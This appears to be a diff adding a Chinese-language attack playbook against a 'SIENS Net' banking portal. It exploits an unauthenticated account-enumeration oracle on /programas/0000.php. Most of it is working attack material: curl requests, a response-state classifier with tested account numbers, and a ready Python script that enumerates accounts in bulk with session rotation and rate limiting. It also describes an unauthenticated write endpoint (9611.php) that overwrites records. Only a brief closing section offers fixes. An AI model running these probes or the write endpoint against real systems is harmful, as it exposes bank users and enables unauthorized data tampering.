@@ -1,0 +1,111 @@
+# SIENS Net 第二实例（siensnet） /programas/0000.php desbloqSenha 未授权账号枚举 oracle
+# 组件：SIENS Net 银行门户（PHP 前端 + COBOL 后端 ROT0001），/programas/<NNNN>.php 程序族
+# 入口：https://<HOST>/programas/0000.php   txt_var=desbloqSenha（"Solicitar Desbloqueio de Acesso"）
+# 性质：零凭据，仅需首页半匿名会话，即可枚举 7 位账号的存在性 / 在职 / 停用状态
+# 定位：与 portal 主机上的同款 oracle 同构，但为**独立实例/独立数据面**，号段分布需单独复测
+
+## 0. 前置
+- 目标 SIENS Net 门户可达；本机若挂 HTTP 代理，curl 必须 --noproxy '*'（requests: trust_env=False），
+  否则代理页会造出假 200/假 403 —— 本类目标的第一误报源。
+- 无需账号、口令、验证码。
+- 响应编码为 ISO-8859-1，判据字符串含葡语重音，需 iconv 解码后再匹配。
+
+## 1. 成对取半匿名会话（Cookie 与 sessao 必须来自同一次 GET）
+#    实测本实例：200 / 34048B；Set-Cookie 名与正文 var sessao 同名同值
+curl -sk --noproxy '*' -c ck.txt "https://<HOST>/index.php" -o index.html
+grep -o 'var sessao = "[^"]*"' index.html
+# -> var sessao = "<SID>"     （SID 即下面 txt 里的 sessao 参数值）
+# 样例（脱敏）：Cookie 名 1ff5bd5ec388c06a2a5138000b2c88df，值 <REDACTED>
+
+## 2. 单点判定请求（form-urlencoded）
+curl -sk --noproxy '*' -b ck.txt -X POST "https://<HOST>/programas/0000.php" \
+  -H "Content-Type: application/x-www-form-urlencoded" \
+  --data "sessao=<SID>&txt_codemp=01&txt_usuario=<7位候补>&txt_acesso=00000001&txt_var=desbloqSenha&txt_cpfcnpj=00000000000&txt_nome=TESTE&txt_email=t@t.com&form=form"
+# 字段说明：
+#   sessao        首页内联 var sessao（与 Cookie 同源）
+#   txt_codemp    企业号，固定 01
+#   txt_usuario   严格 7 位数字（首位=账号类型）
+#   txt_acesso    8 位访问码，占位 00000001（oracle 不校验）
+#   txt_var       固定 desbloqSenha（走"申请解锁"分支，跳过口令）
+#   txt_cpfcnpj   占位 13 个 0；有效账号会停在校验位
+#   txt_nome/txt_email/form  必填占位；缺任一字段会回落首页表单
+
+## 3. 五态判据（均 HTTP 200，只看 div_sMensagem.innerHTML）
+#  「CNPJ/CPF (00000000000000) Incorreto.」
+#       -> 有效且在职（终态，换任何 CPF 文案不变）
+#          实测：1000003 / 0000001 / 0000003 / 0000004 / 0000010 / 0000100 / 0000020
+#  「Usuário (N) suspenso.」
+#       -> 存在但停用（本实例重复 3 次 size=136B 一致）        实测：0000002
+#  「Usuário (N) não cadastrado.」
+#       -> 该号不存在（5000000 两次 md5 均 0a022e65419ffb987f1e24a9c92c9953）
+#          实测：5000000 / 3000001 / 9000001
+#  「PROGRAMA ROT0001 COM ERRO: (... Acesso com vendedor (00000N) desligado ou suspenso ...)」
+#       -> 1xxxxxx 号段存在但售货员离职/停用
+#          实测：1000001 / 1000002 / 1000005 / 1000010 / 1000011
+#  「PROGRAMA ROT0001 COM ERRO: (... Acesso (00000001) com Cobrador (00000N) não cadastrado. (23) ...)」
+#       -> 2xxxxxx 号段存在但收款员未建档
+#          实测：2000000 / 2000003 / 2000005
+#  非 7 位纯数字（前缀/尾随控制符/含字母）：
+#  「Problemas com o tamanho do registro. FIM-REGISTRO: [0FI] ...」-> 后端定长记录越界，无法做区间压缩
+
+## 4. 号段语义（首位数字 = 账号类型）
+#   0xxxxxx  员工 / 系统号
+#   1xxxxxx  售货员 vendedor
+#   2xxxxxx  收款员 cobrador
+#   3/5/9 开头  整段不存在 -> 直接判 none，不逐号消耗配额
+
+## 5. 批量枚举骨架（python3，单线程 + 限速 + 断点续跑）
+import re, time, requests
+S = requests.Session(); S.trust_env = False        # 关键：不吃系统代理
+HOST = "https://<HOST>"
+r = S.get(HOST + "/index.php", verify=False, timeout=20)
+sid = re.search(r'var\s+sessao\s*=\s*"([^"]+)"', r.text).group(1)
+text = r.content.decode("iso-8859-1", "replace")   # 统一按 latin-1 解码
+
+def probe(u, sid):
+    body = {"sessao": sid, "txt_codemp": "01", "txt_usuario": u,
+            "txt_acesso": "00000001", "txt_var": "desbloqSenha",
+            "txt_cpfcnpj": "00000000000", "txt_nome": "TESTE",
+            "txt_email": "t@t.com", "form": "form"}
+    raw = S.post(HOST + "/programas/0000.php", data=body, verify=False, timeout=20).content
+    t = raw.decode("iso-8859-1", "replace")
+    if "Incorreto." in t:               return "VALID_IN_SERVICE"
+    if "desligado ou suspenso" in t:    return "SUSPENDED_VENDOR"
+    if "não cadastrado.(23)" in t:      return "COBRADOR_NAO_CAD"
+    if "suspenso." in t:                return "SUSPENDED_USER"
+    if "não cadastrado." in t:          return "NOT_EXIST"
+    if "FIM-REGISTRO" in t:             return "BAD_FORMAT"
+    return "OTHER"                      # OTHER 先怀疑代理假页/会话失效
+
+# 单线程 + 断点续跑 + 每 N 次换会话
+seen = {}
+def session():
+    rr = S.get(HOST + "/index.php", verify=False, timeout=20)
+    tt = rr.content.decode("iso-8859-1", "replace")
+    return re.search(r'var\s+sessao\s*=\s*"([^"]+)"', tt).group(1)
+
+cur, n = session(), 0
+for i in range(1, 200):                 # 示例：1 号段抽查
+    u = "1%06d" % i
+    if u in seen: continue
+    res = probe(u, cur); seen[u] = res; n += 1
+    open("out.tsv", "a").write(u + "\t" + res + "\n")
+    if res == "OTHER" or n % 400 == 0:  # 遇壳或到达寿命上限 -> 重建会话
+        cur = session()
+    time.sleep(1.5)                     # 目标侧 1.5-3s/请求，间隔别小于 1.5s
+
+## 6. 稳定性 / 证伪
+#  - 同输入重复 3 次应字节级一致（实测 0000002 -> 136B x3；5000000 -> md5 一致 x2）。
+#  - 若不同号返回同一固定文案、或重复抖动 -> 先查会话是否失效 / 是否走代理。
+#  - 若出现大面积 OTHER，停止并重建会话，不要把壳记成 absent。
+
+## 7. 同族程序 9611.php（免登录写入口，危险）
+#  实测：直接 POST txt_processo=03 即回
+#    sns9611.int.03.00000001.<sid>.retorno  +  「Situação (002) gravada com sucesso.」
+#  空表单提交会以空白值覆写目标行。验证前必须 txt_processo=02 存全字段基线，
+#  测完立刻回填并用 txt_processo=00 列表回读确认。
+
+## 8. 修复建议（防守方）
+#  - /programas/*.php 服务端强制登录态，不接受客户端 sessao 单独作凭据；
+#  - ROT0001 未认证阶段对"不存在/停用/在职"统一文案且等时响应；
+#  - 关停 9611.php 的免登录写入口；对 0000.php 加 CAPTCHA 与频控。
